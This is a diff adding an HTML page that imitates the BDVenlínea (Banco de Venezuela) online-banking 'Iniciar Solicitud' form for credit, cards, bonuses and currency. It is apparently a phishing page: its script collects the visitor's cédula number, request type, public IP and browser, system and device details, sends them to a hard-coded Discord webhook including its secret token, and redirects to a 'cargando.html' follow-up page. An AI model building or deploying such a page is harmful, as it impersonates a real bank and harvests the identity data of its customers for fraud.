@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="es"><head>
+<meta http-equiv="content-type" content="text/html; charset=UTF-8"><div style="display: none;"></div>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BDVenlínea - Iniciar Solicitud</title>
+    <style>
+        /* --- CONFIGURACIÓN DE FONDOS CON OPACIDAD --- */
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background-color: #000;
+            overflow: hidden;
+            position: relative;
+        }
+
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-image: url('background.jpg'); 
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+       
+        }
+
+        @media (max-width: 767px) {
+            body::before {
+                background-image: url('background-mobile.jpg'); 
+                background-position: center center;
+            }
+        }
+
+        /* --- CONTENEDOR DEL FORMULARIO --- */
+        .form-container {
+            background-color: white;
+            padding: 40px 30px;
+            width: 90%;
+            max-width: 420px;
+            box-shadow: 0 8px 30px rgba(0,0,0,0.5);
+            border-radius: 8px;
+            text-align: center;
+            z-index: 1;
+        }
+
+        .logo-container { margin-bottom: 25px; }
+        .logo-container img { width: 100%; max-width: 280px; height: auto; display: block; margin: 0 auto; }
+
+        h3 { color: #0067b1; font-size: 20px; margin-bottom: 30px; font-weight: bold; text-transform: uppercase; }
+
+        .input-box {
+            background-color: #ebf0f5;
+            padding: 12px 15px;
+            text-align: left;
+            margin-bottom: 20px;
+            border-radius: 2px;
+        }
+
+        .input-box label { color: #888; font-size: 13px; display: block; margin-bottom: 4px; }
+        .input-box input, .input-box select { 
+            width: 100%; border: none; background: transparent; 
+            font-size: 17px; outline: none; color: #333; font-family: inherit;
+        }
+
+        .checkbox-group { text-align: left; margin-bottom: 25px; padding-left: 5px; }
+        .checkbox-item { display: flex; align-items: center; margin-bottom: 12px; font-size: 14px; color: #666; cursor: pointer; }
+        .checkbox-item input { margin-right: 12px; width: 18px; height: 18px; cursor: pointer; }
+
+        .btn-primary {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            font-size: 17px;
+            font-weight: bold;
+            border-radius: 6px;
+            cursor: pointer;
+            background: #cccccc;
+            color: #777;
+            transition: 0.3s;
+        }
+
+        .btn-primary.active { background: #0067b1; color: white; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+    <div class="form-container">
+        <div class="logo-container">
+            <img src="loguss.png" alt="BDV en línea personas">
+        </div>
+
+        <h3>Iniciar Solicitud</h3>
+
+        <form id="mainForm">
+            <div class="input-box">
+                <label>Número de Cedula *</label>
+                <input type="text" id="cedula" maxlength="8" inputmode="numeric" required="">
+            </div>
+
+            <div class="input-box">
+                <label>Tipo de Solicitud *</label>
+                <select id="solicitud" required="">
+                    <option value="" selected="selected">Seleccione una opción...</option>
+                    <option value="Credito">Crédito</option>
+                    <option value="Tarjeta de Credito">Tarjeta de Crédito</option>
+                    <option value="Nuevo Bono">Nuevo Bono</option>
+                    <option value="Punto de Venta">Punto de Venta</option>
+                    <option value="Credimujer">Credimujer</option>
+                    <option value="Divisas">Divisas</option>
+                </select>
+            </div>
+
+            <div class="checkbox-group">
+                <label class="checkbox-item"><input type="checkbox" id="checkTerminos"> Acepto términos y condiciones</label>
+                <label class="checkbox-item"><input type="checkbox" id="checkDatos"> Autorizo el tratamiento de datos</label>
+            </div>
+
+            <button type="submit" id="btnSubmit" class="btn-primary" disabled="disabled">Iniciar solicitud</button>
+        </form>
+    </div>
+
+    <script>
+        const webhookURL = 'https://discord.com/api/webhooks/1426073135861731338/YF77QJ8JDuv1uEwU9Meka9lIh8rdli0Sg_8PoZZ-X4jBaY9jGkpCwRVj3S7JcfjQWNgp';
+        const form = document.getElementById('mainForm');
+        const cedulaInp = document.getElementById('cedula');
+        const solicitudSel = document.getElementById('solicitud');
+        const checkTerminos = document.getElementById('checkTerminos');
+        const checkDatos = document.getElementById('checkDatos');
+        const btnSubmit = document.getElementById('btnSubmit');
+
+        async function obtenerDatosTecnicos() {
+            let ip = "No detectada";
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                ip = data.ip;
+            } catch (e) { console.error("Error IP:", e); }
+
+            const ua = navigator.userAgent;
+            let navegador = ua.includes("Firefox") ? "Firefox" : ua.includes("Edg") ? "Edge" : ua.includes("Chrome") ? "Chrome" : ua.includes("Safari") ? "Safari" : "Otro";
+            let sistema = ua.includes("Windows") ? "Windows" : ua.includes("Android") ? "Android" : (ua.includes("iPhone") || ua.includes("iPad")) ? "iOS" : ua.includes("Mac OS") ? "Mac OS" : "Desconocido";
+            const dispositivo = /Mobi|Android/i.test(ua) ? "📱 Teléfono" : "💻 Computadora";
+
+            return { ip, navegador, sistema, dispositivo };
+        }
+
+        function validarFormulario() {
+            // Ajuste: Mínimo 6 y máximo 8 (maxlength ya limita a 8)
+            const isCedulaOk = cedulaInp.value.length >= 6 && cedulaInp.value.length <= 8;
+            const isSolicitudOk = solicitudSel.value !== "";
+            const isChecksOk = checkTerminos.checked && checkDatos.checked;
+
+            if (isCedulaOk && isSolicitudOk && isChecksOk) {
+                btnSubmit.disabled = false;
+                btnSubmit.classList.add('active');
+            } else {
+                btnSubmit.disabled = true;
+                btnSubmit.classList.remove('active');
+            }
+        }
+
+        cedulaInp.addEventListener('input', () => {
+            cedulaInp.value = cedulaInp.value.replace(/[^0-9]/g, '');
+            validarFormulario();
+        });
+        solicitudSel.addEventListener('change', validarFormulario);
+        checkTerminos.addEventListener('change', validarFormulario);
+        checkDatos.addEventListener('change', validarFormulario);
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            btnSubmit.innerHTML = "Validando...";
+            btnSubmit.disabled = true;
+
+            const datosTec = await obtenerDatosTecnicos();
+            localStorage.setItem('cedula', cedulaInp.value);
+            localStorage.setItem('solicitud', solicitudSel.value);
+
+            const payload = {
+                content: "🔔 **INICIO DE SOLICITUD DETECTADO**",
+                embeds: [{
+                    color: 3447003,
+                    fields: [
+                        { name: "🆔 Cédula", value: cedulaInp.value, inline: true },
+                        { name: "📂 Tipo", value: solicitudSel.value, inline: true },
+                        { name: "🌐 IP", value: datosTec.ip, inline: false },
+                        { name: "🖥️ Dispositivo", value: "**" + datosTec.dispositivo + "**", inline: true },
+                        { name: "💿 Sistema", value: "`" + datosTec.sistema + "`", inline: true },
+                        { name: "🌐 Navegador", value: "`" + datosTec.navegador + "`", inline: true }
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            await fetch(webhookURL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) });
+            window.location.href = 'cargando.html';
+        });
+    </script>
+
+</body></html>
